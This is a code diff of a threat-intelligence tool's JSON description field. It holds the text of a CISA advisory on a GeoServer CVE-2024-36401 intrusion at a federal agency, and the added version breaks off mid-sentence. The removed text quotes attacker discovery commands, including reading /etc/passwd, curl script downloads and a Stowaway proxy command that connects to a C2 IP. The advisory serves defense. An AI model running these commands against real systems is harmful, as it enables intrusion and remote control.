-            "description": "## Source document\n\n- **File:** sample-report.txt\n- **SHA-256:** `49e2dc82b7afc9d7bb1a9343190b78e6376ca757a9e1f3fea930ebdfd9280d33`\n- **Published:** 2025-09-23 (text\\_header)\n- **Attached:** the original file is attached to this report.\n\n## What CTIParsor extracted\n\n| Object type | Count |\n|---|---|\n| `relationship` | 38 |\n| `indicator` | 37 |\n| `file` | 30 |\n| `attack-pattern` | 22 |\n| `tool` | 7 |\n| `url` | 5 |\n| `ipv4-addr` | 3 |\n| `domain-name` | 2 |\n| `vulnerability` | 2 |\n| `artifact` | 1 |\n| `malware` | 1 |\n\n## Document text\n\nCybersecurity Advisory\n\nCISA Shares Lessons Learned from an Incident Response Engagement\n\nRelease Date\n\nSeptember 23, 2025\n\nAlert Code\n\nAA25-266A\n\nAdvisory at a Glance\n\nExecutive Summary\n\nCISA began incident response efforts at a U.S. federal civilian executive branch (FCEB) agency following the detection of potential malicious activity identified through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA identified three lessons learned from the engagement that illuminate how to effectively mitigate risk, prepare for, and respond to incidents: vulnerabilities were not promptly remediated, the agency did not test or exercise their incident response plan (IRP), and EDR alerts were not continuously reviewed.\n\nKey Actions\n\nPrevent compromise by prioritizing the patching of critical vulnerabilities in public-facing systems and known exploited vulnerabilities.\n\nPrepare for incidents by maintaining, practicing, and updating incident response plans.\n\nPrepare for incidents by implementing comprehensive and verbose logging and aggregate logs in a centralized out-of-band location.\n\nIndicators of Compromise\n\nFor a downloadable copy of indicators of compromise, see:\n\nAA25-266A-JSON.stix\\_.json\n\nAA25-266A-STIX.stix\\_.xml\n\nIntended Audience\n\nOrganizations: FCEB agencies and critical infrastructure organizations.\n\nRoles: Defensive Cybersecurity Analysts, Vulnerability Analysts, Security Systems Managers, Systems Security Analysts, and Cybersecurity Policy and Planning Professionals.\n\nDownload the PDF version of this report\n\nAA25-266A advisory cisa shares lessons learned from ir engagement\n\nIntroduction\n\nThe Cybersecurity and Infrastructure Security Agency (CISA) is releasing this Cybersecurity Advisory to highlight lessons learned from an incident response engagement CISA conducted at a U.S. federal civilian executive branch (FCEB) agency. CISA is publicizing this advisory to reinforce the importance of prompt patching, as well as preparing for incidents by practicing incident response plans and by implementing logging and aggregating logs in a centralized out-of-band location. CISA is also raising awareness about the tactics, techniques, and procedures (TTPs) employed by these cyber threat actors to help organizations safeguard against similar exploits.\n\nCISA began incident response efforts at an FCEB agency after the agency identified potential malicious activity through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA discovered cyber threat actors compromised the agency by exploiting CVE-2024-36401 in a GeoServer about three weeks prior to the EDR alerts. Over the three-week period, the cyber threat actors gained separate initial access to a second GeoServer via the same vulnerability and moved laterally to two other servers.\n\nLeveraging insights CISA gleaned from the organization\u2019s security posture and response, CISA is sharing lessons learned for organizations to mitigate similar compromises (see Lessons Learned for more details):\n\nVulnerabilities were not promptly remediated.\n\nThe cyber threat actors exploited CVE-2024-36401 for initial access on two GeoServers.\n\nThe vulnerability was disclosed 11 days prior to the cyber threat actors accessing the first GeoServer and 25 days prior to them accessing the second GeoServer.\n\nThe agency did not test or exercise their incident response plan (IRP), nor did their IRP enable them to promptly engage third parties and grant third parties access to necessary resources.\n\nThis delayed\u00a0certain elements of CISA\u2019s response as the IRP did not have procedures for involving third-party assistance or for granting third-party access to their security tools.\n\nEDR alerts were not continuously reviewed, and some public-facing systems lacked endpoint protection.\n\nThe activity remained undetected for three weeks; the agency missed an opportunity to detect this activity earlier as they did not observe an alert from a GeoServer and the Web Server did not have endpoint protection.\n\nThese lessons highlight strategies to effectively mitigate risk, enhance preparedness, and respond to incidents with greater efficiency. CISA encourages all organizations to consider the lessons learned and apply the associated recommendations in the Mitigations section of this advisory to improve their security posture.\n\nThis advisory also provides the cyber threat actors\u2019 TTPs and indicators of compromise (IOCs). For a downloadable copy of IOCs, see:\n\nAA25-266A-JSON.stix\\_.json\n\nAA25-266A-STIX.stix\\_.xml\n\nTechnical Details\n\nNote: This advisory uses the MITRE ATT\\&CK\u00ae Matrix for Enterprise framework, version 17. See the MITRE ATT\\&CK Tactics and Techniques section of this advisory for a table of the threat actors\u2019 activity mapped to MITRE ATT\\&CK tactics and techniques.\n\nThreat Actor Activity\n\nCISA responded to a suspected compromise of a large FCEB agency after the agency\u2019s security operations center (SOC) observed multiple endpoint security alerts.\n\nDuring the incident response, CISA discovered that cyber threat actors gained access to the agency\u2019s network on July 11, 2024, by exploiting GeoServer vulnerability CVE 2024-36401 \\[CWE-95: \u201cEval Injection\u201d\\] on a public-facing GeoServer (GeoServer 1). This critical vulnerability, disclosed June 30, 2024, allows unauthenticated users to gain remote code execution (RCE) on affected GeoServer versions \\[1\\]. The cyber threat actors used this vulnerability to download open source tools and scripts and establish persistence in the agency\u2019s network. (CISA added this vulnerability to its Known Exploited Vulnerabilities (KEV) Catalog on July 15, 2024.)\n\nAfter gaining initial access to GeoServer 1, the cyber threat actors gained separate initial access to a second GeoServer (GeoServer 2) on July 24, 2024, by exploiting the same vulnerability. They moved laterally from GeoServer 1 to a web server (Web Server) and then a Structured Query Language (SQL) server. On each server, they uploaded (or attempted to upload) web shells such as China Chopper, along with scripts designed for remote access, persistence, command execution, and privilege escalation. The cyber threat actors also used living off the land (LOTL) techniques.\n\nSee Figure 1 for an overview of the cyber threat actors\u2019 activity and the following sections for detailed threat actors TTPs.\n\nFigure\u00a01. Overview of Threat Actor Activity\n\nReconnaissance\n\nThe cyber threat actors identified CVE-2024-36401 in the organization\u2019s public-facing GeoServer using Burp Suite Burp Scanner \\[T1595.002\\]. CISA detected this scanning activity by analyzing web logs and identifying signatures associated with the tool. Specifically, CISA observed domains linked to Burp Collaborator\u2014a component of Burp Suite used for vulnerability detection\u2014originating from the same IP address the cyber threat actors later used to exploit the GeoServer vulnerability for initial access.\n\nResource Development\n\nThe cyber threat actors used publicly available tools to conduct their malicious operations. In one instance, they gained remote access to the organization\u2019s network and leveraged a commercially available virtual private server (VPS) from a cloud infrastructure provider \\[T1583.003\\].\n\nInitial Access\n\nTo gain initial access to GeoServer 1 and GeoServer 2, the cyber threat actors exploited CVE 2024-36401 \\[T1190\\]. They leveraged this vulnerability to gain RCE by performing \u201ceval injection,\u201d a type of code injection that allows an untrusted user\u2019s input to be evaluated as code. The cyber threat actors likely attempted to load a JavaScript extension to gain webserver information as an Apache wicket on GeoServer 1. However, their efforts were likely unsuccessful, as CISA observed attempts to access the .js file returning 404 responses in the web logs, indicating that the server could not find the requested URL.\n\nPersistence\n\nThe cyber threat actors primarily used web shells \\[T1505.003\\] on internet-facing hosts, along with cron jobs (scheduled commands that run automatically at specified times) \\[T1053.003\\], and valid accounts \\[T1078\\] for persistence. CISA also identified the creation of accounts\u2014although these accounts were later deleted\u2014with no evidence indicating further use.\n\nPrivilege Escalation\n\nThe cyber threat actors attempted to escalate privileges with the publicly available dirtycow tool \\[2\\], which can be used to exploit CVE-2016-5195 \\[CWE-362: \u201cRace Condition\u201d\\] \\[T1068\\]. After compromising web service accounts, they escalated their local privileges to transition away from these service accounts (it is unknown how they escalated privileges).\n\nNote: CVE-2016-5195 affects Linux kernel 2.x through 4.x before 4.8.3 and allows users to escalate privileges. CISA added this CVE to its KEV Catalog on March 3, 2022.\n\nDefense Evasion\n\nTo evade detection, the cyber threat actors employed indirect command execution via .php web shells and xp\\_cmdshell \\[T1202\\] and abused Background Intelligence Transfer Service (BITS) jobs \\[T1197\\]. CISA also observed files on GeoServer 1 named RinqQ.exe and RingQ.rar, which likely refer to a publicly available defense evasion tool called RingQ \\[3\\], that the cyber threat actors staged for potential use.\n\nNote: CISA could not recover most of the files on the host to confirm their contents.\n\nCredential Access\n\nOnce inside the organization\u2019s network, the cyber threat actors primarily relied on brute force techniques \\[T1110\\] to obtain passwords for lateral movement and privilege escalation. They also accessed service accounts by exploiting their associated services.\n\nDiscovery\n\nAfter gaining initial access, the cyber threat actors conducted discovery to facilitate lateral movement. They performed ping sweeps of hosts within specific subnets \\[T1018\\] and downloaded the fscan tool \\[4\\] to scan the organization\u2019s network. CISA identified the use of the fscan tool by analyzing evidence of its output found on disk. (Note:\u00a0fscan is publicly available on GitHub and is capable of port scanning, fingerprinting, and web vulnerability detection\u2014among other functions.) Between July 15 and 31, 2024, the cyber threat actors conducted extensive network and vulnerability scanning using fscan and linux-exploit-suggester2.pl. CISA\u2019s host forensics analysts uncovered this activity by reviewing remnants the cyber threat actors left on disk.\n\nGeoServer 1\n\nThe cyber threat actors leveraged CVE-2024-36401 to execute the following host discovery commands on GeoServer 1:\n\nuname-a\n\ndf-h\n\nenv\n\nps -aux\n\nipconfig \\[T1016\\]\n\ndate\n\nwho -b\n\nrpm -qa polkit\n\nnetstat -ano \\[T1049\\]\n\nAdditionally, they employed LOTL techniques for user, service, filesystem, and network discovery on GeoServer 1:\n\ncat /etc/passwd \\[T1087.001\\]\n\ncat /etc/resolv.conf\n\ncat /usr/local/apache-tomcat-9.0.89/webapps/geoserver/WEB-INF/web.xml\n\ncat /etc/redhat-release \\[T1082\\]\n\ncat /etc/os-release\n\nThe cyber threat actors then used curl commands to download a shell script named mm.sh (which they renamed to aa.sh) and a zip file named aaa.zip to the /tmp/ directory.\n\nSubsequently, they enumerated the internal network from GeoServer 1, identifying Secure Shell (SSH) listeners, File Transfer Protocol (FTP) servers, file servers, and web servers \\[T1046\\] by using the fscan tool. (Note: CISA observed endpoint logs that showed the cyber threat actors uploaded fscan to the compromised host and ran it against internal systems.) The actors then attempted to brute force login credentials for the exploited web services to gain remote access, achieve RCE, or move laterally.\n\nThe cyber threat actors also conducted ping sweeps of several hosts within the organization\u2019s internal subnets using fscan. Their use of the -nobr and -nopoc flags for fscan indicated that this scan excluded brute forcing or vulnerability scanning, respectively.\n\nSQL Server\n\nCISA observed the following discovery commands on the organization\u2019s SQL server:\n\nwhoami \\[T1033\\]\n\nipconfig /all\n\nping -n 1 8.8.8.8\n\nsysteminfo\n\ntasklist \\[T1057\\]\n\ndir c:\\\\ \\[T1083\\]\n\ndir c:\\\\Users\n\ntype c:\\\\Last.txt\n\ntype c:\\\\inetpub\\\\wwwroot\n\ntype c:\\\\inetpub\\\\\n\ndir c:\\\\inetpub\\\\wwwroot\n\ndir c:\\\\\n\ndir c:\\\\ifwapps\n\ndir d:\\\\\n\ndir e:\\\\\n\nnet group \"domain admins\" /domain\n\ntype C:\\\\Windows\\\\System32\\\\inetsrv\\\\config\\\\applicationHost.config\n\ndir c:\\\\ifwapps\\\\Tier1Utilities\n\nnetstat -ano\n\ncurl\n\nnet user\n\ntasklist\n\nGeoServer 2\n\nBased on images CISA received of GeoServer 2, CISA observed the bash history of a user that showed the use of Burp Collaborator to execute encoded host and network discovery commands.\n\nLateral Movement\n\nIn one instance, the cyber threat actors moved laterally from the Web Server to the SQL Server by enabling xp\\_cmdshell for RCE on GeoServer 1.\n\nCommand and Control\n\nThe cyber threat actors used PowerShell \\[T1059.001\\] and bitsadmin getfile to download payloads \\[T1105\\].\n\nThey used Stowaway \\[5\\], a publicly available multi-level proxy tool, to establish C2 \\[T1090\\]. Stowaway enabled the cyber threat actors to bypass the organization\u2019s intranet restrictions and access internal network resources by forwarding traffic from their C2 server through the Web Server. They wrote Stowaway to disk using a tomcat service account.\n\nThe actors then executed Stowaway via /var/tmp/agent -c 45.32.22.62:4441 -s f86bc7ff68aff3ad \u2013up http \u2013reconnect 10.\n\nTo test their level of access, the cyber threat actors performed a ping sweep of multiple hosts in a particular subnet of the organization\u2019s network. Next, the cyber threat actors downloaded a modified version of Stowaway using a curl command, successfully establishing an outbound connection with their C2 server using HTTP over TCP/4441.\n\nOn July 14, 2024, the cyber threat actors executed /tmp/mm.sh on the Web Server followed by an encoded command to execute Stowaway. The contents of this file could not be recovered. Additionally, they used Stowaway to establish a second C2 connection over TCP/50012, likely serving as a backup C2 channel.\n\nCISA discovered evidence of various files hosted on the C2 server, including numerous publicly available tools and scripts:\n\nRingQ antivirus defense evasion tool (RingQ.exe, RingQ.rar)\n\nIOX proxy tool (iox.rar)\n\nBusyBox trojan multi-tool (busybox)\n\nWinRAR archive tool (Rar.exe)\n\nStowaway proxy tool (agent, agent.tar, agent.zip, agentu.exe)\n\nWeb shells (Handx.ashx, start\\_tomcat.jsp)\n\nVarious shell scripts (mm.sh, t.py, t1.sh, c.bat)\n\nDetection\n\nThe cyber threat actors remained undetected in the organization\u2019s environment for three weeks before the organization\u2019s SOC identified the compromise using their EDR tool. On July 31, 2024, their EDR tool identified a\u00a01.txt file uploaded as suspected malware on the SQL Server. The SOC responded to additional alerts when the cyber threat actors transferred\u00a01.txt to the SQL Server through\u00a0bitsadmin after attempting other LOTL techniques, such as leveraging PowerShell and\u00a0certutil. The alerts\u00a0generated by this activity on the SQL server prompted the SOC to contain the server, initiate an investigation, request assistance from CISA, and uncover malicious activity on GeoServer 1.\n\nLessons Learned\n\nCISA is sharing the following lessons learned based on what CISA learned about the organization\u2019s security posture through incident detection and response activities.\n\nVulnerabilities were not promptly remediated.\n\nThe cyber threat actors exploited CVE-2024-36401 for initial access on two GeoServers.\n\nThe vulnerability was disclosed June 30, 2024, and the cyber threat actors exploited it for initial access to GeoServer 1 on July 11, 2024.\n\nThe vulnerability was added to CISA\u2019s KEV Catalog on July 15, 2024, and by July 24, 2024, the vulnerability was not patched when the cyber threat actors exploited it for access to GeoServer 2.\n\nNote: FCEB agencies are required to remediate vulnerabilities in CISA\u2019s KEV Catalog within prescribed timeframes under Binding Operational Directive (BOD) 22-01. July 24, 2024, was within the KEV-required patching window for this CVE. However, CISA encourages FCEB agencies and critical infrastructure organizations to address KEV catalog vulnerabilities immediately as part of their vulnerability management plan.\n\nThe agency did not test or exercise their IRP, nor did their IRP enable them to promptly engage third parties and grant third parties\u2019 access to necessary resources.\n\nOn Aug. 1, 2024, upon discovering the endpoint alerts, the agency conducted remote triage of affected systems and used their EDR tool to contain the intrusion.\n\nAfter containment, the agency engaged CISA to investigate potential threat actor persistence in their environment.\n\nTheir IRP did not have procedures for bringing in third parties for assistance, which hampered CISA\u2019s efforts to respond to the incident quickly and efficiently.\n\nThe agency could not provide CISA remote access to their security information and event management (SIEM) tool, which initially kept CISA from reviewing all available logs, hindering CISA\u2019s analysis.\n\nThe agency had to go through their change control board process before CISA could deploy their EDR agents.\n\nThe agency could have proactively identified these roadblocks by testing their IRP, such as via a tabletop exercise, but had not tested their plan for a long period.\n\nEDR alerts were not continuously reviewed, and some public-facing systems lacked endpoint protection.\n\nThe activity remained undetected for three weeks; the agency missed an opportunity to detect this activity on July 15, 2024, as they did not observe an alert from GeoServer 1 where the EDR detected the Stowaway tool.\n\nThe Web Server lacked endpoint protection.\n\nIndicators of Compromise\n\nSee Table 1 for IOCs associated with this activity.\n\nDisclaimer: The IP addresses in this advisory were observed in August 2024, and some may be associated with legitimate activity. Organizations are encouraged to investigate the activity around these IP addresses prior to taking action, such as blocking. Activity should not be attributed as malicious without analytical evidence to support they are used at the direction of, or controlled by, threat actors.\n\nTable\u00a01. IOCs\n\nIOC \\| Type \\| Date \\| Description\n\n45.32.22.62 \\| IPv4 \\| Mid-July to early August 2024 \\| C2 Server IP Address\n\n45.17.43.250 \\| IPv4 \\| Mid-July to early August 2024 \\| C2 Server IP Address\n\n0777EA1D01DAD6DC261A6B602205E2C8 \\| MD5 \\| Mid-July to early August 2024 \\| China Chopper Web Shell\n\nfeda15d3509b210cb05eacc22485a78c \\| MD5 \\| Mid-July to early August 2024 \\| Generic PHP Web Shell\n\nC9F4C41C195B25675BFA860EB9B45945 \\| MD5 \\| Mid-July to early August 2024 \\| Linux Exploit CVE-2016-5195\n\nB7B3647E06F23B9E83D0B1CCE3E71642 \\| MD5 \\| Mid-July to early August 2024 \\| Dirtycow\n\n64e3a3458b3286caaac821c343d4b208 \\| MD5 \\| Mid-July to early August 2024 \\| Stowaway Proxy Tool\n\n20b70dac937377b6d0699a44721acd80 \\| MD5 \\| Mid-July to early August 2024 \\| Unknown Downloaded Executable\n\nde778443619f37e2224898a9a800fa78 \\| MD5 \\| Mid-July to early August 2024 \\| Unknown Downloaded Executable\n\nMITRE ATT\\&CK Tactics and Techniques\n\nSee Table 2 through Table 11 for all referenced threat actor tactics and techniques.\n\nTable\u00a02. Reconnaissance\n\nTechnique Title \\| ID \\| Use\n\nActive Scanning: Vulnerability Scanning \\| T1595.002 \\| The cyber threat actors performed active scanning to identify vulnerabilities they could use for initial access.\n\nTable\u00a03. Resource Development\n\nTechnique Title \\| ID \\| Use\n\nAcquire Infrastructure: Virtual Private Server \\| T1583.003 \\| The cyber threat actors gained remote access to the victim\u2019s network using a desktop behind a virtual private server (VPS).\n\nTable 4. Initial Access\n\nTechnique Title \\| ID \\| Use\n\nExploit Public-Facing Application \\| T1190 \\| The cyber threat actors exploited CVE 2024-36401 on two of the organization\u2019s public-facing GeoServers.\n\nTable 5. Execution\n\nTechnique Title \\| ID \\| Use\n\nCommand and Scripting Interpreter: PowerShell \\| T1059.001 \\| The cyber threat actors used PowerShell to download a payload.\n\nTable 6. Defense Evasion\n\nTechnique Title \\| ID \\| Use\n\nIndirect Command Execution \\| T1202 \\| The cyber threat actors employed indirect command execution via web shells.\n\nTable 7. Persistence\n\nTechnique Title \\| ID \\| Use\n\nBITS Jobs \\| T1197 \\| The cyber threat actors abused BITS jobs.\n\nScheduled Task/Job: Cron \\| T1053.003 \\| The cyber threat actors established persistence through cron jobs.\n\nServer Software Component: Web Shell \\| T1505.003 \\| The cyber threat actors uploaded web shells for persistence.\n\nValid Accounts \\| T1078 \\| The cyber threat actors used valid accounts for persistence.\n\nTable 8. Privilege Escalation\n\nTechnique Title \\| ID \\| Use\n\nExploitation for Privilege Escalation \\| T1068 \\| The cyber threat actors attempted to exploit CVE-2016-5195 to escalate privileges.\n\nTable 9. Credential Access\n\nTechnique Title \\| ID \\| Use\n\nBrute Force \\| T1110 \\| The cyber threat actors used brute force techniques to obtain login credentials for web services.\n\nTable 10. Discovery\n\nTechnique Title \\| ID \\| Use\n\nAccount Discovery: Local Account \\| T1087.001 \\| The cyber threat actors used cat /etc/passwd to discover local users.\n\nFile and Directory Discovery \\| T1083 \\| The cyber threat actors used dir c:\\\\, dir d:\\\\, dir e:\\\\, and type c:\\\\ commands to identify files and directories on the SQL server.\n\nNetwork Service Discovery \\| T1046 \\| The cyber threat actors used fscan to identify SSH listeners and FTP servers.\n\nProcess Discovery \\| T1057 \\| The cyber threat actors used tasklist on the SQL server.\n\nRemote System Discovery \\| T1018 \\| The cyber threat actors performed ping sweeps of hosts within specific subnets.\n\nSystem Information Discovery \\| T1082 \\| The cyber threat actors used cat /etc/redhat-release and cat /etc/os-release commands to get Red Hat Enterprise Linux (RHEL) and Linux operating system information.\n\nSystem Network Configuration Discovery \\| T1016 \\| The cyber threat actors used ipconfig to check GeoServer 1\u2019s and the SQL server\u2019s network configurations.\n\nSystem Network Connections Discovery \\| T1049 \\| The cyber threat actors executed commands such as netstat to obtain a listing of network connections to or from the systems they compromised.\n\nSystem Owner/User Discovery \\| T1033 \\| The cyber threat actors used whoami on the SQL server.\n\nTable\u00a011. Command and Control\n\nTechnique Title \\| ID \\| Use\n\nIngress Tool Transfer \\| T1105 \\| The cyber threat actors used PowerShell and bitsadmin getfile to download payloads.\n\nProxy \\| T1090 \\| The cyber threat actors used a connection proxy to direct traffic from their C2 server.\n\nMitigations\n\nCISA recommends organizations implement the mitigations below to improve cybersecurity posture based on lessons learned from the engagement. These mitigations align with the Cross-Sector Cybersecurity Performance Goals (CPGs) developed by CISA and the National Institute of Standards and Technology (NIST). The CPGs provide a minimum set of practices and protections that CISA and NIST recommend all organizations implement. CISA and NIST based the CPGs on existing cybersecurity frameworks and guidance to protect against the most common and impactful threats, tactics, techniques, and procedures. Visit CISA\u2019s Cross-Sector Cybersecurity Performance Goals for more information on the CPGs, including additional recommended baseline protections.\n\nEstablish a vulnerability management plan that includes procedures for prioritization and emergency patching.\n\nPrioritize patching of known exploited vulnerabilities listed in the KEV catalog.\n\nCISA urges organizations to address KEV catalog vulnerabilities immediately.\n\nPrioritize patching vulnerabilities in high-risk systems, including public facing systems as they are attractive targets for threat actors.\n\nEnsure high-risk systems are identified and prioritized for rapid patching by implementing asset management practices and conducting an asset inventory.\n\nContinuously discover and validate internet-facing assets through automated asset management and scanning (e.g., attack surface management tools, vulnerability scanners).\n\nConsider using a configuration management database (CMDB) with discovery and vulnerability tools to enrich asset context and support automated prioritization.\n\nForm a dedicated team responsible for assessing and implementing emergency patches, this team should include representatives from IT, security, and relevant business units.\n\nMaintain, practice, and update cybersecurity IRPs\u00a0\\[CPG 2.S, 5.A\\].\n\nPrepare a written IRP policy and IRP with senior leadership support.\n\nThe policy should identify purpose and objectives, what constitutes an incident, prioritization or severity ratings of incidents, clear escalation procedures, IR personnel, and plans for notification, interaction and information sharing with media, law enforcement, and partners.\n\nThe IRP should identify:\n\nKey personnel with knowledge of the network\n\nKey resources and courses of action (COAs) for containment and eradication in the event of compromise.\n\nProcedures for granting third parties prompt access to networks and security tools.\n\nThis should include processes for expediating deployment of EDR and other security tools through change control boards (CCBs).\n\nThe IRP should include procedures for establishing out-of-band communications systems and accounts in case primary systems are compromised or not available (such as with ransomware incidents).\n\nPeriodically test the IRP under real-world conditions, such as via purple team engagements and tabletop exercises.\n\nDuring the test, include engagement with third party incident responders and external EDR agents and other tools.\n\nFollowing the test, update the IRP as necessary.\n\nSee CISA\u2019s Tabletop Exercise Packages for resources designed to assist organizations with conducting their own exercises.\n\nFor more information on IRPs, see the National Institute of Science and Technology\u2019s (NIST\u2019s) SP 800-61 Rev. 3, Incident Response Recommendations and Considerations for Cybersecurity Risk Management: A CSF 2.0 Community Profile.\n\nImplement comprehensive (i.e., large coverage) and verbose (i.e., detailed) logging and aggregate logs in an out-of-band, centralized location.\n\nPrepare SOCs with sufficient resources to monitor collected logs and responses to malicious cyber threat activity.\n\nConsider using a SIEM solution for log aggregation and management.\n\nIdentify, alert on, and investigate abnormal network activity (as threat actor activity generates unusual network traffic across all phases of the attack chain).\n\nAbnormal activity to look for includes:\n\nRunning scans to discover other network connected devices.\n\nRunning commands to list, add, or alter administrator accounts.\n\nUsing PowerShell to download and execute remote programs.\n\nRunning scripts not usually seen on a network.\n\nFor additional information, see joint guide Identifying and Mitigating Living off the Land Techniques, which provides prioritized detection recommendations that enable behavior analytics, anomaly detection, and proactive hunting.\n\nIn addition to the above, CISA recommends organizations implement the following mitigations based on threat actor activity:\n\nRequire phishing-resistant MFA\u00a0for access to all privileged accounts and email services accounts \\[CPG 2.H\\].\n\nImplement allowlisting for applications, scripts, and network traffic to prevent unauthorized execution and access.\n\nValidate Security Controls\n\nIn addition to applying mitigations, CISA recommends exercising, testing, and validating your organization\u2019s security program against the threat behaviors mapped to the MITRE ATT\\&CK Matrix for Enterprise framework in this advisory. CISA recommends testing your existing security controls inventory to assess how they perform against the ATT\\&CK techniques described in this advisory.\n\nTo get started:\n\nSelect an ATT\\&CK technique described in this advisory (see Table 3 through Table 11).\n\nAlign your security technologies against the technique.\n\nTest your technologies against the technique.\n\nAnalyze your detection and prevention technologies\u2019 performance.\n\nRepeat the process for all security technologies to obtain a set of comprehensive performance data.\n\nTune your security program, including people, processes, and technologies, based on the data generated by this process.\n\nCISA recommends continually testing your security program, at scale, in a production environment to ensure optimal performance against the MITRE ATT\\&CK techniques identified in this advisory.\n\nResources\n\nIncident Response Plan (IRP) Basics\n\nIdentifying and Mitigating Living Off the Land Techniques\n\nPhishing-Resistant Multi-Factor Authentication (MFA) Success Story: USDA\u2019s Fast IDentity Online (FIDO) Implementation\n\nDisclaimer\n\nThe information in this report is being provided \u201cas is\u201d for informational purposes only. CISA does not endorse any commercial entity, product, company, or service, including any entities, products, or services linked within this document. Any reference to specific commercial entities, products, processes, or services by service mark, trademark, manufacturer, or otherwise, does not constitute or imply endorsement, recommendation, or favoring by CISA.\n\nVersion History\n\nSeptember 23, 2025: Initial version.\n\nApendix: Key Events Timeline\n\nDate/Time \\| Relevant Host \\| Event\n\nJuly 1, 2024 \\| n/a \\| CVE-2024-36401 published.\n\nJuly 11, 2024 \\| GeoServer 1 \\| Initial Access to GeoServer 1.\n\nJuly 15, 2024 \\| n/a \\| CVE-2024-36401 added to CISA\u2019s Known Exploited Vulnerabilities Catalog.\n\nJuly 15, 2024 \\| GeoServer 1 \\| EDR detects Stowaway tool on GeoServer 1.\n\nJuly 24, 2024 \\| GeoServer 2 \\| Initial Access to GeoServer 2.\n\nJuly 31, 2024 \\| Web Server \\| Initial Access to Web Server.\n\nJuly 31, 2024 \\| SQL Server \\| Initial Access to SQL Server.\n\nAug. 1, 2024 \\| SQL Server, GeoServer 1 \\| Organization observes SQL Alert and contains SQL Server and GeoServer 1.\n\nAug. 1, 2024 \\| n/a \\| The impacted organization requested assistance from CISA.\n\nAug. 5, 2024 \\| n/a \\| CISA began forensic artifact analysis.\n\nAug. 6, 2024 \\| GeoServer 2 \\| Last observed threat actors\u2019 activity\u2014discovery commands on GeoServer 2.\n\nAug. 8 \u2013 Sept. 3, 2024 \\| n/a \\| CISA conducted their full incident response.\n\nNotes\n\n\\[1\\] \u201cGeoServer/GeoServer,\u201d GitHub, published July 1, 2024, hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w.\n\n\\[2\\] \u201cfirefart/dirtycow,\u201d GitHub, last modified 2021,\u00a0hxxps://github.com/firefart/dirtycow.\n\n\\[3\\] \u201cT4y1oR/RingQ\u201d GitHub, last modified February 19, 2025. hxxps://github.com/T4y1oR/RingQ.\n\n\\[4\\] \u201cshadow1ng/fscan,\u201d GitHub, last modified July 2025, hxxps://github.com/shadow1ng/fscan.\n\n\\[5\\] \u201cph4ntonn/Stowaway,\u201d GitHub, last modified April 2025,\u00a0hxxps://github.com/ph4ntonn/Stowaway.",
+            "description": "## Source document\n\n- **File:** sample-report.txt\n- **SHA-256:** `49e2dc82b7afc9d7bb1a9343190b78e6376ca757a9e1f3fea930ebdfd9280d33`\n- **Published:** 2025-09-23 (text\\_header)\n- **Attached:** the original file is attached to this report.\n\n## What CTIParsor extracted\n\n| Object type | Count |\n|---|---|\n| `relationship` | 36 |\n| `indicator` | 35 |\n| `file` | 30 |\n| `attack-pattern` | 22 |\n| `tool` | 7 |\n| `url` | 5 |\n| `ipv4-addr` | 3 |\n| `vulnerability` | 2 |\n| `artifact` | 1 |\n| `malware` | 1 |\n\n## Document text\n\nCybersecurity Advisory\n\nCISA Shares Lessons Learned from an Incident Response Engagement\n\nRelease Date\n\nSeptember 23, 2025\n\nAlert Code\n\nAA25-266A\n\nAdvisory at a Glance\n\nExecutive Summary\n\nCISA began incident response efforts at a U.S. federal civilian executive branch (FCEB) agency following the detection of potential malicious activity identified through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA identified three lessons learned from the engagement that illuminate how to effectively mitigate risk, prepare for, and respond to incidents: vulnerabilities were not promptly remediated, the agency did not test or exercise their incident response plan (IRP), and EDR alerts were not continuously reviewed.\n\nKey Actions\n\nPrevent compromise by prioritizing the patching of critical vulnerabilities in public-facing systems and known exploited vulnerabilities.\n\nPrepare for incidents by maintaining, practicing, and updating incident response plans.\n\nPrepare for incidents by implementing comprehensive and verbose logging and aggregate logs in a centralized out-of-band location.\n\nIndicators of Compromise\n\nFor a downloadable copy of indicators of compromise, see:\n\nAA25-266A-JSON.stix\\_.json\n\nAA25-266A-STIX.stix\\_.xml\n\nIntended Audience\n\nOrganizations: FCEB agencies and critical infrastructure organizations.\n\nRoles: Defensive Cybersecurity Analysts, Vulnerability Analysts, Security Systems Managers, Systems Security Analysts, and Cybersecurity Policy and Planning Professionals.\n\nDownload the PDF version of this report\n\nAA25-266A advisory cisa shares lessons learned from ir engagement\n\nIntroduction\n\nThe Cybersecurity and Infrastructure Security Agency (CISA) is releasing this Cybersecurity Advisory to highlight lessons learned from an incident response engagement CISA conducted at a U.S. federal civilian executive branch (FCEB) agency. CISA is publicizing this advisory to reinforce the importance of prompt patching, as well as preparing for incidents by practicing incident response plans and by implementing logging and aggregating logs in a centralized out-of-band location. CISA is also raising awareness about the tactics, techniques, and procedures (TTPs) employed by these cyber threat actors to help organizations safeguard against similar exploits.\n\nCISA began incident response efforts at an FCEB agency after the agency identified potential malicious activity through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA discovered cyber threat actors compromised the agency by exploiting CVE-2024-36401 in a GeoServer about three weeks prior to the EDR alerts. Over the three-week period, the cyber threat actors gained separate initial access to a second GeoServer via the same vulnerability and moved laterally to two other servers.\n\nLeveraging insights CISA gleaned from the organization\u2019s security posture and response, CISA is sharing lessons learned for organizations to mitigate similar compromises (see Lessons Learned for more details):\n\nVulnerabilities were not promptly remediated.\n\nThe cyber threat actors exploited CVE-2024-36401 for initial access on two GeoServers.\n\nThe vulnerability was disclosed 11 days prior to the cyber threat actors accessing the first GeoServer and 25 days prior to them accessing the second GeoServer.\n\nThe agency did not test or exercise their incident response plan (IRP), nor did their IRP enable them to promptly engage third parties and grant third parties access to necessary resources.\n\nThis delayed\u00a0certain elements of CISA\u2019s response as the IRP did not have procedures for involving third-party assistance or for granting third-party access to their security tools.\n\nEDR alerts were not continuously reviewed, and some public-facing systems lacked endpoint protection.\n\nThe activity remained undetected for three weeks; the agency missed an opportunity to detect this activity earlier as they did not observe an alert from a GeoServer and the Web Server did not have endpoint protection.\n\nThese lessons highlight strategies to effectively mitigate risk, enhance preparedness, and respond to incidents with greater efficiency. CISA encourages all organizations to consider the lessons learned and apply the associated recommendations in the Mitigations section of this advisory to improve their security posture.\n\nThis advisory also provides the cyber threat actors\u2019 TTPs and indicators of compromise (IOCs). For a downloadable copy of 